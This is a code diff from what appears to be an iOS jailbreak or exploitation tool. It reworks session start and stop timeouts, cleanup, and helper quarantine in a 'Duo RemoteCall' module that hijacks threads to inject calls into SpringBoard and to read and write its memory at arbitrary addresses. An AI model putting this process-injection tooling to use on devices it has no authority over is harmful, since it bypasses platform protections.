+    if (actionsMayBeInstalled && !targetGone) {
         gRCDuoCleanupRequiresReboot = YES;
+        gRCDuoCleanupRebootTargetPID = springBoardPID;
         RCLog(logger,
-              @"RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1");
+              @"RC DUO CLEANUP target_handler_retained=1 reason=threads-ro-rotated reboot_required=1 pid=%d",
+              springBoardPID);
+    }
+    if (gRCDuoHelperQuarantined) {
+        gRCDuoCleanupRequiresReboot = YES;
+        gRCDuoCleanupRebootTargetPID = springBoardPID;
+        RCLog(logger,
+              @"RC DUO CLEANUP helper_quarantined=1 reboot_required=1 pid=%d",
+              springBoardPID);
     }
     if (!success && firstExceptionReceived && !firstExceptionReplied) {
         NSError *replyError = nil;
@@ -11405,20 +12914,23 @@ cleanup:
     }
 
     BOOL helperReleaseSafe = postTargetQuiesced;
+    BOOL helpersReleased = YES;
     if (!targetParked && !helperReleaseSafe &&
         (MACH_PORT_VALID(dummyThreadMach) ||
          MACH_PORT_VALID(pacSigner.thread))) {
         helperReleaseSafe = RCQuiesceTransport(
-            180000, logger, NULL, @"cleanup-helpers");
+            kRCDuoHelperTransportTimeoutMs, logger, NULL, @"cleanup-helpers");
     }
     if (MACH_PORT_VALID(selfThreadMach)) {
         mach_port_deallocate(mach_task_self(), selfThreadMach);
     }
     if (MACH_PORT_VALID(dummyThreadMach)) {
-        if (dummyMutexSafe && helperReleaseSafe) {
+        if (dummyMutexSafe && helperReleaseSafe &&
+            RCDuoUnhideDummy(dummyThread, logger)) {
             thread_terminate(dummyThreadMach);
             mach_port_deallocate(mach_task_self(), dummyThreadMach);
         } else {
+            helpersReleased = NO;
             RCLog(logger,
                 @"RC DUO CLEANUP dummy_quarantined=1 reason=mutex-or-unload-unproven reboot_required=1");
         }
@@ -11427,10 +12939,18 @@ cleanup:
         if (helperReleaseSafe && !pacSigner.optionsMarked) {
             RCDestroyPACSigner(&pacSigner);
         } else {
+            helpersReleased = NO;
             RCLog(logger,
                   @"RC DUO CLEANUP pac_signer_quarantined=1 reboot_required=1");
+            RCDuoParkPACSigner(&pacSigner, logger);
         }
     }
+    // Everything but the handler was put back. The handler's receive right goes
+    // with this process, and the next one's session replaces the dead handler:
+    // seen on an iPhone18,2, same SpringBoard, new Cyanide process.
+    gRCDuoCleanupReopenSuffices = success && helpersReleased && !machineFlagsLeft &&
+        !gRCDuoHelperQuarantined && !targetParked && !injectionPatched &&
+        !guardPatched && !guardFieldsPatched;
     if (!actionsMayBeInstalled) RCDestroyPort(exceptionPort);
     if (!success && error) {
         *error = operationError ?: RCError(99, @"Duo RemoteCall failed");
@@ -11438,6 +12958,12 @@ cleanup:
     if (!success) {
         RCLog(logger, @"RC DUO FAIL error=%@",
               operationError.localizedDescription ?: @"unknown");
+        if (!injectionPatched && operationError) {
+            terminus_backend_note_dynamic_session_arm_failure(
+                (int)operationError.code);
+        }
+    } else {
+        terminus_backend_note_dynamic_session_success();
     }
     return success;
 }
@@ -11445,7 +12971,11 @@ cleanup:
 static void *RCDuoGeneralThreadMain(void *argument) {
     (void)argument;
     NSError *error = nil;
-    BOOL ok = RCRunDuoRemoteCall(NO, NO, NO, YES, YES, nil, NULL,
+    /* Match the proven one-shot path and target the process's first/main
+     * thread. The non-main second-thread target is the path that failed at
+     * the post-wake trigger. */
+    BOOL ok = RCRunDuoRemoteCall(NO, NO, NO, YES, NO,
+                                 gRCDuoGeneral.targetProcessName, nil, NULL,
                                  gRCDuoGeneralLogger, &error);
 
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -11453,6 +12983,7 @@ static void *RCDuoGeneralThreadMain(void *argument) {
         gRCDuoGeneral.failed = YES;
         RCDuoGeneralStoreErrorLocked(error ? (int)error.code : 194, error);
     }
+    atomic_store(&gRCDuoGeneralStartStalled, NO);
     gRCDuoGeneral.threadStarted = NO;
     gRCDuoGeneral.active = NO;
     gRCDuoGeneral.ready = NO;
@@ -11462,8 +12993,40 @@ static void *RCDuoGeneralThreadMain(void *argument) {
     return NULL;
 }
 
+enum {
+    kRCDuoGeneralStartTimeoutSeconds = 90,
+    kRCDuoGeneralStartLogIntervalSeconds = 15,
+    kRCDuoGeneralStopTimeoutSeconds = 20,
+};
+
+static BOOL RCDuoGeneralDeadlineAfterSeconds(time_t seconds,
+                                             struct timespec *out) {
+    struct timespec now = {0};
+    if (clock_gettime(CLOCK_REALTIME, &now) != 0) return NO;
+    *out = (struct timespec){ .tv_sec = now.tv_sec + seconds,
+                              .tv_nsec = now.tv_nsec };
+    return YES;
+}
+
+static BOOL RCDuoGeneralDeadlinePassed(const struct timespec *deadline) {
+    struct timespec now = {0};
+    if (clock_gettime(CLOCK_REALTIME, &now) != 0) return NO;
+    return now.tv_sec > deadline->tv_sec ||
+        (now.tv_sec == deadline->tv_sec && now.tv_nsec >= deadline->tv_nsec);
+}
+
+BOOL krw_duo_general_session_start_stalled(void) {
+    return atomic_load(&gRCDuoGeneralStartStalled);
+}
+
 BOOL krw_duo_general_session_start(krw_log_block_t logger,
                                    NSError **error) {
+    return krw_duo_general_session_start_for_process("SpringBoard", logger, error);
+}
+
+BOOL krw_duo_general_session_start_for_process(const char *processName,
+                                               krw_log_block_t logger,
+                                               NSError **error) {
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.apiMutex);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
@@ -11472,6 +13035,16 @@ BOOL krw_duo_general_session_start(krw_log_block_t logger,
         pthread_mutex_unlock(&gRCDuoGeneral.apiMutex);
         if (error) *error = RCError(190,
             @"a Duo general session is already running");
+        return NO;
+    }
+    // Never spawn the general-session worker with NULL Effective(): worker
+    // code dereferences kKRWDuoRemoteCallOffsetsCurrent directly. Static rows
+    // return non-NULL here; dynamic/force-live targets must resolve live first.
+    if (!KRWDuoRemoteCallOffsetsEffective()) {
+        pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+        pthread_mutex_unlock(&gRCDuoGeneral.apiMutex);
+        if (error) *error = RCError(69,
+            @"live RemoteCall offsets are not resolved yet");
         return NO;
     }
     gRCDuoGeneral.threadStarted = YES;
@@ -11483,9 +13056,14 @@ BOOL krw_duo_general_session_start(krw_log_block_t logger,
     gRCDuoGeneral.commandPending = NO;
     gRCDuoGeneral.commandDone = NO;
     gRCDuoGeneral.commandOK = NO;
+    gRCDuoGeneral.livePump = NO;
+    gRCDuoGeneral.livePumpMs = 25;
     gRCDuoGeneral.errorCode = 0;
     gRCDuoGeneral.errorMessage[0] = '\0';
     gRCDuoGeneral.targetPID = 0;
+    strlcpy(gRCDuoGeneral.targetProcessName,
+            (processName && processName[0]) ? processName : "SpringBoard",
+            sizeof(gRCDuoGeneral.targetProcessName));
     gRCDuoGeneral.generation = 0;
     gRCDuoGeneralLogger = logger;
     int createResult = pthread_create(&gRCDuoGeneral.thread, NULL,
@@ -11503,8 +13081,61 @@ BOOL krw_duo_general_session_start(krw_log_block_t logger,
             @"could not create the Duo general session thread");
         return NO;
     }
+    // Bounded wait: an unbounded cond_wait here held apiMutex forever when a
+    // second session stalled in worker/carrier I/O (issue #399), leaving
+    // force-quit as the only way out. Keep apiMutex released on timeout and do
+    // NOT join a thread that never reached ready; threadStarted stays YES until
+    // its thread main exits, preventing a concurrent second session thread.
+    struct timespec hardDeadline = {0};
+    BOOL haveDeadline = RCDuoGeneralDeadlineAfterSeconds(
+        kRCDuoGeneralStartTimeoutSeconds, &hardDeadline);
+    uint64_t waitStartNs = clock_gettime_nsec_np(CLOCK_UPTIME_RAW);
+    unsigned nextLogSeconds = kRCDuoGeneralStartLogIntervalSeconds;
+    BOOL timedOut = NO;
     while (!gRCDuoGeneral.ready && !gRCDuoGeneral.failed) {
-        pthread_cond_wait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex);
+        if (!haveDeadline) {
+            pthread_cond_wait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex);
+            continue;
+        }
+        struct timespec slice = {0};
+        RCDuoGeneralDeadlineAfterSeconds(kRCDuoGeneralStartLogIntervalSeconds,
+                                         &slice);
+        if (slice.tv_sec > hardDeadline.tv_sec ||
+            (slice.tv_sec == hardDeadline.tv_sec &&
+             slice.tv_nsec > hardDeadline.tv_nsec)) {
+            slice = hardDeadline;
+        }
+        pthread_cond_timedwait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex,
+                               &slice);
+        if (gRCDuoGeneral.ready || gRCDuoGeneral.failed) break;
+        if (RCDuoGeneralDeadlinePassed(&hardDeadline)) {
+            timedOut = YES;
+            break;
+        }
+        uint64_t elapsedS = (clock_gettime_nsec_np(CLOCK_UPTIME_RAW) -
+                             waitStartNs) / NSEC_PER_SEC;
+        if (elapsedS >= nextLogSeconds) {
+            nextLogSeconds = (unsigned)elapsedS +
+                kRCDuoGeneralStartLogIntervalSeconds;
+            RCLog(logger, @"RC DUO START waiting for ready elapsed_s=%llu",
+                  (unsigned long long)elapsedS);
+        }
+    }
+    if (timedOut) {
+        gRCDuoGeneral.stop = YES;
+        gRCDuoGeneral.commandPending = NO;
+        atomic_store(&gRCDuoGeneralStartStalled, YES);
+        pthread_cond_broadcast(&gRCDuoGeneral.cond);
+        pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+        gRCDuoGeneralLogger = nil;
+        pthread_mutex_unlock(&gRCDuoGeneral.apiMutex);
+        RCLog(logger, @"RC DUO START timeout=1 wait_s=%d reopen_required=1",
+              kRCDuoGeneralStartTimeoutSeconds);
+        if (error) *error = RCError(237, [NSString stringWithFormat:
+            @"Duo SpringBoard session did not become ready within %d s; "
+             "close Cyanide and open it again before retrying",
+             kRCDuoGeneralStartTimeoutSeconds]);
+        return NO;
     }
     BOOL success = gRCDuoGeneral.ready && !gRCDuoGeneral.failed;
     if (success) {
@@ -11543,21 +13174,45 @@ void krw_duo_general_session_stop(void) {
     }
     gRCDuoGeneral.stop = YES;
     pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    struct timespec deadline = {0};
+    BOOL haveDeadline = RCDuoGeneralDeadlineAfterSeconds(
+        kRCDuoGeneralStopTimeoutSeconds, &deadline);
+    while (gRCDuoGeneral.threadStarted) {
+        if (!haveDeadline) {
+            pthread_cond_wait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex);
+            continue;
+        }
+        pthread_cond_timedwait(&gRCDuoGeneral.cond, &gRCDuoGeneral.mutex,
+                               &deadline);
+        if (!gRCDuoGeneral.threadStarted) break;
+        if (RCDuoGeneralDeadlinePassed(&deadline)) break;
+    }
+    BOOL exited = !gRCDuoGeneral.threadStarted;
+    if (exited) {
+        gRCDuoGeneral.threadStarted = NO;
+        gRCDuoGeneral.active = NO;
+        gRCDuoGeneral.ready = NO;
+        gRCDuoGeneral.commandPending = NO;
+        gRCDuoGeneral.commandDone = YES;
+        pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    } else {
+        // Thread did not exit within the budget: leave threadStarted set so
+        // no second session spawns over it, and require a fresh process.
+        atomic_store(&gRCDuoGeneralStartStalled, YES);
+    }
     pthread_mutex_unlock(&gRCDuoGeneral.mutex);
-    pthread_join(gRCDuoGeneral.thread, NULL);
-    pthread_mutex_lock(&gRCDuoGeneral.mutex);
-    gRCDuoGeneral.threadStarted = NO;
-    gRCDuoGeneral.active = NO;
-    gRCDuoGeneral.ready = NO;
-    gRCDuoGeneral.commandPending = NO;
-    gRCDuoGeneral.commandDone = YES;
-    pthread_cond_broadcast(&gRCDuoGeneral.cond);
-    pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+    if (!exited) {
+        RCLog(gRCDuoGeneralLogger,
+              @"RC DUO STOP timeout=1 thread_still_running=1 reopen_required=1");
+    }
     gRCDuoGeneralLogger = nil;
     pthread_mutex_unlock(&gRCDuoGeneral.apiMutex);
 }
 
 BOOL krw_duo_general_session_active(void) {
+    // Persistent helper owns the target session; the app only holds a proxy.
+    if (terminus_backend_is_helper_client())
+        return terminus_backend_helper_duo_active();
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     BOOL active = gRCDuoGeneral.threadStarted &&
@@ -11567,7 +13222,16 @@ BOOL krw_duo_general_session_active(void) {
     return active;
 }
 
+KRWDuoSessionLoss krw_duo_general_session_loss(void) {
+    return (KRWDuoSessionLoss)atomic_load(&gRCDuoTargetLoss);
+}
+
 pid_t krw_duo_general_session_pid(void) {
+    if (terminus_backend_is_helper_client()) {
+        pid_t pid = 0;
+        terminus_backend_helper_duo_pid(&pid);
+        return pid;
+    }
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     pid_t pid = gRCDuoGeneral.targetPID;
@@ -11576,6 +13240,11 @@ pid_t krw_duo_general_session_pid(void) {
 }
 
 uint64_t krw_duo_general_session_generation(void) {
+    if (terminus_backend_is_helper_client()) {
+        uint64_t generation = 0;
+        terminus_backend_helper_duo_generation(&generation);
+        return generation;
+    }
     pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
     pthread_mutex_lock(&gRCDuoGeneral.mutex);
     uint64_t generation = gRCDuoGeneral.generation;
@@ -11642,12 +13311,61 @@ BOOL krw_duo_general_call_name(const char *name, const uint64_t *args,
             @"Duo general call name was empty");
         return NO;
     }
+    if (terminus_backend_is_helper_client()) {
+        uint64_t helperResult = 0;
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_call_name(name, args,
+                                                        &helperResult,
+                                                        &helperError);
+        if (result) *result = helperResult;
+        if (!ok && error)
+            *error = RCError(196, helperError ?: @"Duo general call failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandCallName, name, 0, args, 0,
                               NULL, 0, result, error);
 }
 
+BOOL krw_duo_general_run_loop(unsigned milliseconds, NSError **error) {
+    if (terminus_backend_is_helper_client()) {
+        if (error) *error = RCError(233,
+            @"the helper's session can't run the main run loop on request");
+        return NO;
+    }
+    const uint64_t args[8] = {milliseconds, 0, 0, 0, 0, 0, 0, 0};
+    return RCDuoGeneralSubmit(RCDuoGeneralCommandRunLoop, NULL, 0, args, 0,
+                              NULL, 0, NULL, error);
+}
+
+void krw_duo_general_set_live_pump(BOOL enabled, unsigned sliceMs) {
+    pthread_once(&gRCDuoGeneralInitOnce, RCDuoGeneralInitOnce);
+    pthread_mutex_lock(&gRCDuoGeneral.mutex);
+    if (enabled) {
+        if (sliceMs < 5) sliceMs = 5;
+        if (sliceMs > RCDuoLivePumpMaxMs) sliceMs = RCDuoLivePumpMaxMs;
+        gRCDuoGeneral.livePumpMs = sliceMs;
+    }
+    /* Asked for once a second: only a change has to wake the session. */
+    if (gRCDuoGeneral.livePump != enabled) {
+        gRCDuoGeneral.livePump = enabled;
+        pthread_cond_broadcast(&gRCDuoGeneral.cond);
+    }
+    pthread_mutex_unlock(&gRCDuoGeneral.mutex);
+}
+
 BOOL krw_duo_general_call_address(uint64_t address, const uint64_t *args,
                                   uint64_t *result, NSError **error) {
+    if (terminus_backend_is_helper_client()) {
+        uint64_t helperResult = 0;
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_call_address(address, args,
+                                                           &helperResult,
+                                                           &helperError);
+        if (result) *result = helperResult;
+        if (!ok && error)
+            *error = RCError(196, helperError ?: @"Duo general call failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandCallAddress, NULL, address,
                               args, 0, NULL, 0, result, error);
 }
@@ -11658,6 +13376,14 @@ BOOL krw_duo_general_read(uint64_t address, void *buffer, size_t size,
         if (error) *error = RCError(197,
             @"Duo general read buffer was NULL");
         return NO;
+    }
+    if (terminus_backend_is_helper_client()) {
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_read(address, buffer, size,
+                                                   &helperError);
+        if (!ok && error)
+            *error = RCError(197, helperError ?: @"Duo general read failed");
+        return ok;
     }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandRead, NULL, 0, NULL, address,
                               buffer, size, NULL, error);
@@ -11670,26 +13396,36 @@ BOOL krw_duo_general_write(uint64_t address, const void *buffer, size_t size,
             @"Duo general write buffer was NULL");
         return NO;
     }
+    if (terminus_backend_is_helper_client()) {
+        NSString *helperError = nil;
+        BOOL ok = terminus_backend_helper_duo_write(address, buffer, size,
+                                                    &helperError);
+        if (!ok && error)
+            *error = RCError(198, helperError ?: @"Duo general write failed");
+        return ok;
+    }
     return RCDuoGeneralSubmit(RCDuoGeneralCommandWrite, NULL, 0, NULL, address,
                               (void *)buffer, size, NULL, error);
 }
 
 BOOL krw_duo_remotecall_getpid(pid_t *remotePID, krw_log_block_t logger,
                                NSError **error) {
-    return RCRunDuoRemoteCall(NO, NO, NO, NO, NO, nil, remotePID, logger,
-                              error);
+    return RCRunDuoRemoteCall(NO, NO, NO, NO, NO, "SpringBoard", nil, remotePID,
+                              logger, error);
 }
 
 BOOL krw_duo_remote_call(void (^progress)(NSInteger),
                          krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(YES, NO, NO, NO, NO, progress, NULL, logger,
-                              error);
+    return RCRunDuoRemoteCall(YES, NO, NO, NO, NO, "SpringBoard", progress, NULL,
+                              logger, error);
 }
 
 BOOL krw_duo_five_icon_demo(krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(NO, YES, NO, NO, NO, nil, NULL, logger, error);
+    return RCRunDuoRemoteCall(NO, YES, NO, NO, NO, "SpringBoard", nil, NULL,
+                              logger, error);
 }
 
 BOOL krw_duo_memory_probe(krw_log_block_t logger, NSError **error) {
-    return RCRunDuoRemoteCall(NO, NO, YES, NO, YES, nil, NULL, logger, error);
+    return RCRunDuoRemoteCall(NO, NO, YES, NO, YES, "SpringBoard", nil, NULL,
+                              logger, error);
 }
